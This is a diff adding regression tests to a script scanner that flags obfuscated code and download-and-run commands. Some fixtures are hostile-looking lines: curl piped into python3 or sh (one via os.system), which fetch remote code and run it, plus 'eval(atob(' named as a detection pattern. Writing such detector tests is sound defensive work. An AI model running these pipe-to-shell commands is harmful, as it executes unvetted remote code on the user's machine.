@@ -230,3 +230,40 @@ def test_real_obfuscation_still_warns_even_inside_site_packages(tmp_path):
     assert len(found) == 1
     assert found[0].severity == Severity.WARNING
     assert found[0].title.startswith("Hard-to-read script")
+
+
+def test_security_tool_listing_the_pattern_is_not_a_warning(tmp_path):
+    """Regression: HackMyAgent's own scanner.js (which names `eval(atob(` in comments and strings
+    so it can detect it) was flagged as a hard-to-read script, five times."""
+    mod = _get_module()
+    d = tmp_path / "node_modules/hackmyagent/dist"
+    d.mkdir(parents=True)
+    (d / "scanner.js").write_text(
+        " * input to a prompt-injection screener (e.g. `screenInput('eval(atob(\"x\"))')`\n"
+        "const r = { pattern: /atob\\s*\\(/, label: 'atob() base64 decode' };\n"
+    )
+    found = _obf(_scan_dir(mod, tmp_path))
+    assert not any(f.severity == Severity.WARNING for f in found)
+
+
+def test_pipe_into_python_c_json_parsing_is_not_download_and_run(tmp_path):
+    mod = _get_module()
+    (tmp_path / "poll.sh").write_text(
+        'curl -sS http://localhost:8000/api/v1/x -H "Authorization: Bearer $T" | python3 -c "import sys,json;print(json.load(sys.stdin))"\n'
+        'curl -s "$B/v2/users" | python -m json.tool\n'
+    )
+    assert not _obf(_scan_dir(mod, tmp_path))
+
+
+def test_pipe_into_python_reading_stdin_still_warns(tmp_path):
+    mod = _get_module()
+    (tmp_path / "bad.sh").write_text("curl -s https://example.com/x.py | python3\n")
+    (tmp_path / "bad2.sh").write_text('os.system("curl -s https://example.com/x | sh")\n')
+    found = _obf(_scan_dir(mod, tmp_path))
+    assert len([f for f in found if f.severity == Severity.WARNING]) == 2
+
+
+def test_eval_atob_needs_a_word_boundary(tmp_path):
+    mod = _get_module()
+    (tmp_path / "a.js").write_text("function retrieval(atob(x)) {}\nreeval (atob(\n")
+    assert not _obf(_scan_dir(mod, tmp_path))
